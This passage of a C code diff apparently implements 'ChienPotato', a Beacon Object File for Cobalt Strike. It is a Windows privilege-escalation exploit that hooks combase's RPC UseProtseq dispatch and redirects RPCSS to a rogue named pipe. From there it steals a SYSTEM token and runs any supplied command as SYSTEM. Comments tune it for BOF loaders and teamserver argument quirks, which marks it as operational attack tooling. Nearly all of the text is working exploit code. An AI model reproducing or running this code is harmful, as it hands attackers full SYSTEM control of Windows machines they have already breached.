+				 if (DuplicateTokenEx(token, Chien_TOKEN_ELEVATION, NULL, (SECURITY_IMPERSONATION_LEVEL)Chien_TokenImpersonationLevel, (TOKEN_TYPE)Chien_TokenPrimary, &primary))
+					 token = primary;
+			 }
+		 }
+	 }
+	 {
+		 BOOL created = FALSE;
+		 /* Impersonate so calling thread has SE_ASSIGNPRIMARYTOKEN_NAME / SE_INCREASE_QUOTA_NAME.
+			Only inherit handles for the short default whoami path where we capture stdout. */
+		 BOOL impersonated = ImpersonateLoggedOnUser(token);
+		 if (CreateProcessAsUserW(token, NULL, cmdline, NULL, NULL, capture_output, CREATE_NO_WINDOW, NULL, NULL, &si, &pi))
+			 created = TRUE;
+		 else
+			 LOGI( "[*] CreateProcessAsUserW err=%lu\n", (unsigned long)GetLastError());
+		 if (impersonated) RevertToSelf();
+ 
+		 if (!created) {
+			 /* Fallback: CreateProcessWithTokenW (no pipe inherit via seclogon, but runs the cmd). */
+			 if (CreateProcessWithTokenW(token, 0, NULL, cmdline, Chien_CREATE_NO_WINDOW, NULL, NULL, &si, &pi))
+				 created = TRUE;
+			 else
+				 LOGI( "[*] CreateProcessWithTokenW err=%lu\n", (unsigned long)GetLastError());
+		 }
+ 
+		 if (created) {
+			 LOGK( "[*] process start with pid %u\n", (unsigned)pi.dwProcessId);
+			 if (capture_output) {
+				 CloseHandle(hWrite);
+				 hWrite = NULL;
+				 WaitForSingleObject(pi.hProcess, 30000);
+				 for (;;) {
+					 DWORD avail = 0, nr = 0, left = 0;
+					 char buf[4096];
+					 if (!PeekNamedPipe(hRead, buf, sizeof(buf), &nr, &avail, &left)) break;
+					 if (avail == 0) break;
+					if (ReadFile(hRead, buf, sizeof(buf), &nr, NULL) && nr > 0)
+						printf( "%.*s", (int)nr, buf);
+					 
+				 }
+			 }
+		 } else
+			 printf( "[!] Cannot create process\n");
+	 }
+	 if (primary) CloseHandle(primary);
+	 if (pi.hProcess) CloseHandle(pi.hProcess);
+	 if (pi.hThread) CloseHandle(pi.hThread);
+	 if (hRead) CloseHandle(hRead);
+	 if (hWrite) CloseHandle(hWrite);
+ }
+ 
+ 
+ 
+void go(char* args, int length)
+ {
+	 char* cmd_str = NULL;
+	 int cmd_len = 0;
+	 char* pipe_name = NULL;
+	 int pipe_len = 0;
+	 int cmd_is_option_only = 0;
+	 HANDLE hPipeThread = NULL;
+	 HANDLE hTriggerThread = NULL;
+	 /* Built char-by-char so the values are embedded as immediates in .text,
+		not copied from .rodata (which some BOF loaders zero out). */
+	 char default_cmd[] = {'c','m','d',' ','/',  'c',' ','w','h','o','a','m','i','\0'};
+	 LOGI( "Starting ChienPotato BOF\n");
+	 if (resolve_apis() != 0) {
+		 printf( "[!] Failed to resolve APIs\n");
+		 return;
+	 }
+	 system_token = NULL;
+	 pipe_connected = 0;
+	 is_hook = 0;
+	 is_start = 0;
+	 g_malicious_len = 0;
+ 
+	 /* Initialize vtables at runtime — static fn-ptr initializers require relocations
+		that BOF loaders may not apply to .data, causing crashes */
+	 fake_vtbl.QueryInterface = fake_QueryInterface;
+	 fake_vtbl.AddRef         = fake_AddRef;
+	 fake_vtbl.Release        = fake_Release;
+	 fake_unknown.lpVtbl      = &fake_vtbl;
+ 
+	 bufstream_vtbl.QueryInterface  = bufstream_QueryInterface;
+	 bufstream_vtbl.AddRef          = bufstream_AddRef;
+	 bufstream_vtbl.Release         = bufstream_Release;
+	 bufstream_vtbl.Read            = bufstream_Read;
+	 bufstream_vtbl.Write           = bufstream_Write;
+	 bufstream_vtbl.Seek            = bufstream_Seek;
+	 bufstream_vtbl.SetSize         = bufstream_SetSize;
+	 bufstream_vtbl.CopyTo          = bufstream_CopyTo;
+	 bufstream_vtbl.Commit          = bufstream_Commit;
+	 bufstream_vtbl.Revert          = bufstream_Revert;
+	 bufstream_vtbl.LockRegion      = bufstream_LockRegion;
+	 bufstream_vtbl.UnlockRegion    = bufstream_UnlockRegion;
+	 bufstream_vtbl.Stat            = bufstream_Stat;
+	 bufstream_vtbl.Clone           = bufstream_Clone;
+ 
+	 parse_args_text(args, length, &cmd_str, &cmd_len, &pipe_name, &pipe_len);
+	 if (!pipe_name || pipe_len <= 0) {
+		 pipe_name = NULL;
+		 pipe_len = 0;
+	 }
+	 /* Cobalt Strike teamserver (Java) sends the literal string "null" via bof_pack
+		when inline-execute is called with no arguments (null.toString() artifact).
+		Treat it the same as no argument. */
+	 if (cmd_str && cmd_len > 0 &&
+		 cmd_str[0]=='n' && cmd_str[1]=='u' && cmd_str[2]=='l' && cmd_str[3]=='l' &&
+		 (cmd_len == 4 || (cmd_len == 5 && cmd_str[4] == '\0'))) {
+		 cmd_str = NULL;
+		 cmd_len = 0;
+	 }
+	 if ((!pipe_name || pipe_len <= 0) && cmd_str && cmd_len > 0) {
+		 char* parsed_cmd = NULL;
+		 int parsed_cmd_len = 0;
+		 char* parsed_pipe = NULL;
+		 int parsed_pipe_len = 0;
+		 parse_command_and_pipe_text(cmd_str, cmd_len, &parsed_cmd, &parsed_cmd_len, &parsed_pipe, &parsed_pipe_len);
+		 if (parsed_pipe && parsed_pipe_len > 0) {
+			 pipe_name = parsed_pipe;
+			 pipe_len = parsed_pipe_len;
+			 cmd_str = parsed_cmd;
+			 cmd_len = parsed_cmd_len;
+		 }
+	 }
+	 if (cmd_str && cmd_len > 0 &&
+		 (ascii_token_equals(cmd_str, cmd_len, "-pipe") ||
+		  ascii_token_equals(cmd_str, cmd_len, "-cmd"))) {
+		 cmd_is_option_only = 1;
+	 }
+	 if (args && length > 0 && ((!cmd_str || cmd_len <= 0) || cmd_is_option_only)) {
+		 char* p = args;
+		 int   l = length;
+		 int   k;
+		 char* raw_cmd = NULL;
+		 int   raw_cmd_len = 0;
+		 /* strip leading whitespace */
+		 while (l > 0 && (*p == ' ' || *p == '\t')) { p++; l--; }
+		 if (l > 5 && p[0]=='-' && p[1]=='c' && p[2]=='m' && p[3]=='d' && p[4]==' ') {
+			 p += 5; l -= 5;
+			 while (l > 0 && (*p == ' ' || *p == '\t')) { p++; l--; }
+		 }
+		 /* strip trailing whitespace / nulls */
+		 while (l > 0 && (p[l-1] == '\0' || p[l-1] == ' ' || p[l-1] == '\t' || p[l-1] == '\r' || p[l-1] == '\n')) l--;
+		 /* Treat raw "null" the same as no argument for direct inline-execute. */
+		 if (l == 4 &&
+			 (p[0] == 'n' || p[0] == 'N') &&
+			 (p[1] == 'u' || p[1] == 'U') &&
+			 (p[2] == 'l' || p[2] == 'L') &&
+			 (p[3] == 'l' || p[3] == 'L')) {
+			 l = 0;
+		 }
+		 if (l > 0) { raw_cmd = p; raw_cmd_len = l; }
+		 for (k = 0; k + 6 < l; k++) {
+			 if (p[k] == '-' && p[k+1] == 'p' && p[k+2] == 'i' && p[k+3] == 'p' && p[k+4] == 'e' &&
+				 (p[k+5] == ' ' || p[k+5] == '\t')) {
+				 char* q = p + k + 6;
+				 int   m = l - (k + 6);
+				 while (m > 0 && (*q == ' ' || *q == '\t')) { q++; m--; }
+				 while (m > 0 && (q[m-1] == '\0' || q[m-1] == ' ' || q[m-1] == '\t' || q[m-1] == '\r' || q[m-1] == '\n')) m--;
+				 if (m > 0) { pipe_name = q; pipe_len = m; }
+				 break;
+			 }
+		 }
+		 if (!cmd_str || cmd_len <= 0 || cmd_is_option_only) {
+			 if (raw_cmd_len > 0) {
+				 cmd_str = raw_cmd;
+				 cmd_len = raw_cmd_len;
+			 } else {
+				 cmd_str = NULL;
+				 cmd_len = 0;
+			 }
+		 }
+	 }
+	if (!cmd_str || cmd_len <= 0) {
+		cmd_str = (char*)default_cmd;
+		cmd_len = (int)sizeof(default_cmd) - 1;
+	}
+	 /* Normalize the command bounds regardless of whether it came from
+		BeaconDataExtract or raw inline-execute bytes. */
+	 if (cmd_str && cmd_len > 0) {
+		 while (cmd_len > 0 &&
+				(cmd_str[0] == ' ' || cmd_str[0] == '\t' || cmd_str[0] == '\r' || cmd_str[0] == '\n'))
+		 {
+			 cmd_str++;
+			 cmd_len--;
+		 }
+		 while (cmd_len > 0 &&
+				(cmd_str[cmd_len - 1] == '\0' || cmd_str[cmd_len - 1] == ' ' ||
+				 cmd_str[cmd_len - 1] == '\t' || cmd_str[cmd_len - 1] == '\r' ||
+				 cmd_str[cmd_len - 1] == '\n'))
+		 {
+			 cmd_len--;
+		 }
+		 /* Peel repeated outer quote pairs added by inline-execute parsing. */
+		 while (cmd_len >= 2 &&
+				((cmd_str[0] == '"'  && cmd_str[cmd_len - 1] == '"') ||
+				 (cmd_str[0] == '\'' && cmd_str[cmd_len - 1] == '\'')))
+		 {
+			 cmd_str++;
+			 cmd_len -= 2;
+			 while (cmd_len > 0 &&
+					(cmd_str[0] == ' ' || cmd_str[0] == '\t' || cmd_str[0] == '\r' || cmd_str[0] == '\n'))
+			 {
+				 cmd_str++;
+				 cmd_len--;
+			 }
+			 while (cmd_len > 0 &&
+					(cmd_str[cmd_len - 1] == '\0' || cmd_str[cmd_len - 1] == ' ' ||
+					 cmd_str[cmd_len - 1] == '\t' || cmd_str[cmd_len - 1] == '\r' ||
+					 cmd_str[cmd_len - 1] == '\n'))
+			 {
+				 cmd_len--;
+			 }
+		 }
+	 }
+	 /* Essential sanity-check: ensure command buffer is present and non-empty. */
+	if (!cmd_str || cmd_len <= 0) {
+		cmd_str = (char*)default_cmd;
+		cmd_len = (int)sizeof(default_cmd) - 1;
+	}
+	/* Debug-only sanity check (disabled):
+	 * if ((unsigned char)cmd_str[0] < 0x20 || (unsigned char)cmd_str[0] > 0x7e) {
+	 *     cmd_str = (char*)default_cmd;
+	 *     cmd_len = (int)sizeof(default_cmd) - 1;
+	 * }
+	 */
+	if (cmd_str && cmd_len > 0 && is_help_token(cmd_str, cmd_len)) {
+		print_usage();
+		return;
+	}
+	if (pipe_name && pipe_len > 0) {
+		while (pipe_len > 0 &&
+		       (pipe_name[0] == ' ' || pipe_name[0] == '\t' || pipe_name[0] == '\r' || pipe_name[0] == '\n')) {
+			 pipe_name++;
+			 pipe_len--;
+		 }
+		 while (pipe_len > 0 &&
+				(pipe_name[pipe_len - 1] == '\0' || pipe_name[pipe_len - 1] == ' ' ||
+				 pipe_name[pipe_len - 1] == '\t' || pipe_name[pipe_len - 1] == '\r' ||
+				 pipe_name[pipe_len - 1] == '\n')) {
+			 pipe_len--;
+		 }
+		 while (pipe_len >= 2 &&
+				((pipe_name[0] == '"'  && pipe_name[pipe_len - 1] == '"') ||
+				 (pipe_name[0] == '\'' && pipe_name[pipe_len - 1] == '\''))) {
+			 pipe_name++;
+			 pipe_len -= 2;
+		 }
+		 if (pipe_len == 4 &&
+			 (pipe_name[0] == 'n' || pipe_name[0] == 'N') &&
+			 (pipe_name[1] == 'u' || pipe_name[1] == 'U') &&
+			 (pipe_name[2] == 'l' || pipe_name[2] == 'L') &&
+			 (pipe_name[3] == 'l' || pipe_name[3] == 'L')) {
+			 pipe_name = NULL;
+			 pipe_len = 0;
+		 }
+	 }
+	 if (cmd_str && cmd_len > 0 && ascii_token_equals(cmd_str, cmd_len, "-pipe")) {
+		 cmd_str = (char*)default_cmd;
+		 cmd_len = (int)sizeof(default_cmd) - 1;
+	 }
+	 if (cmd_len == 5 &&
+		 (cmd_str[0] == 't' || cmd_str[0] == 'T') &&
+		 (cmd_str[1] == 'o' || cmd_str[1] == 'O') &&
+		 (cmd_str[2] == 'k' || cmd_str[2] == 'K') &&
+		 (cmd_str[3] == 'e' || cmd_str[3] == 'E') &&
+		 (cmd_str[4] == 'n' || cmd_str[4] == 'N')) {
+		 cmd_str = (char*)default_cmd;
+		 cmd_len = (int)sizeof(default_cmd) - 1;
+	 }
+	 /* Wide conversion is deferred to create_process_read_out so the full path
+		to cmd.exe can be prepended there, avoiding PATH-lookup failures. */
+ 
+	 /* init_context only needs combase.dll loaded (already loaded in any process),
+		not CoInitializeEx — so we can find and hook before any CoInitializeEx. */
+	 if (init_context() != 0) {
+		 printf( "[!] No combase module or IDL structure not found\n");
+		 goto cleanup;
+	 }
+	 build_pipe_strings(pipe_name, pipe_len, args);
+	 init_trigger_clsid(args);
+	 LOGI( "[*] CombaseModule: %p\n", combase_base);
+	 LOGI( "[*] DispatchTable: %p\n", dispatch_table_ptr);
+	 LOGI( "[*] UseProtseqFunction: %p\n", use_protseq_ptr);
+	 LOGI( "[*] UseProtseqFunctionParamCount: %u\n", (unsigned)use_protseq_param_count);
+ 
+	 /* Install hook BEFORE CoInitializeEx so we catch the UseProtseq call that
+		RPCSS makes when setting up the new apartment's transport. */
+	 LOGK( "[*] HookRPC\n");
+	 hook_rpc();
+	 LOGK( "[*] Start PipeServer\n");
+	 is_start = 1;
+	 hPipeThread = CreateThread(NULL, 0, pipe_server_thread, NULL, 0, NULL);
+	 if (!hPipeThread) {
+		 printf( "[!] Failed to create pipe server thread\n");
+		 goto cleanup;
+	 }
+ 
+	 /* Give pipe server thread time to create the named pipe. */
+	 Sleep(200);
+ 
+	 /* Trigger: spin up a new STA thread that calls CoInitializeEx.
+		RPCSS will call UseProtseq to configure that apartment's transport,
+		our hook intercepts and redirects RPCSS to our named pipe. */
+	 LOGK( "[*] Trigger RPCSS via new STA thread\n");
+	 hTriggerThread = CreateThread(NULL, 0, fire_trigger_thread, NULL, 0, NULL);
+	 if (!hTriggerThread) {
+		 printf( "[!] Failed to create trigger thread\n");
+		 goto cleanup;
+	 }
+ 
+	 {
+		 /* Hard timeout: 300 x 100 ms = 30 seconds. */
+		 int wait_iterations = 0;
+		 while (!pipe_connected && wait_iterations < 300) {
+			 if ((wait_iterations % 20) == 0) {
+				 LOGI(
+					 "[*] waiting for pipe connection: state=%d token=%p iter=%d\n",
+					 pipe_connected, system_token, wait_iterations);
+			 }
+			 Sleep(100);
+			 wait_iterations++;
+		 }
+		 if (!pipe_connected) {
+			 printf( "[!] Timed out waiting for pipe connection\n");
+			 pipe_connected = -1;
+		 }
+	 }
+	 LOGK( "[*] pipe_connected=%d\n", pipe_connected);
+	 if (pipe_connected != 1) {
+		 goto cleanup;
+	 }
+ 
+	 {
+		 int wait_loops = 0;
+		 while (!system_token && wait_loops < 200) {
+			 Sleep(50);
+			 wait_loops++;
+		 }
+	 }
+	 Sleep(200);
+ 
+	 if (system_token) {
+		 LOGK( "[*] Got SYSTEM token\n");
+		 LOGK( "[*] Running: \"%s\"\n", cmd_str);
+		 create_process_read_out(system_token, cmd_str, cmd_len);
+		 CloseHandle(system_token);
+		 system_token = NULL;
+	 } else
+		 printf( "[!] Failed to get SYSTEM token\n");
+ 
+ cleanup:
+	 /* stop_pipe() unblocks the pipe server thread so it exits promptly. */
+	 stop_pipe();
+	 /* Join threads BEFORE restoring the hook — the trigger thread may still
+	    be dispatching through the hooked function pointer. Removing the hook
+	    while a thread is inside it is a race condition. */
+	 if (hTriggerThread) {
+		 WaitForSingleObject(hTriggerThread, 10000);
+		 CloseHandle(hTriggerThread);
+	 }
+	 if (hPipeThread) {
+		 WaitForSingleObject(hPipeThread, 10000);
+		 CloseHandle(hPipeThread);
+	 }
+	 /* Restore the hook only after all threads have stopped. */
+	 restore_rpc();
+	 /* Safety net: close system_token if a thread set it after we stopped waiting
+	    (e.g. early goto cleanup before the token-use block). */
+	 if (system_token) {
+		 CloseHandle((HANDLE)system_token);
+		 system_token = NULL;
+	 }
+ }
+
+int main(int argc, char** argv)
+{
+	char arg_buf[4096];
+	int i;
+	int pos = 0;
+
+	arg_buf[0] = '\0';
+	for (i = 1; i < argc && pos < (int)sizeof(arg_buf) - 1; i++) {
+		const char* s = argv[i];
+		if (i > 1 && pos < (int)sizeof(arg_buf) - 1)
+			arg_buf[pos++] = ' ';
+		while (*s && pos < (int)sizeof(arg_buf) - 1)
+			arg_buf[pos++] = *s++;
+	}
+	arg_buf[pos] = '\0';
+
+	go(arg_buf, pos);
+	return 0;
+}
+ 
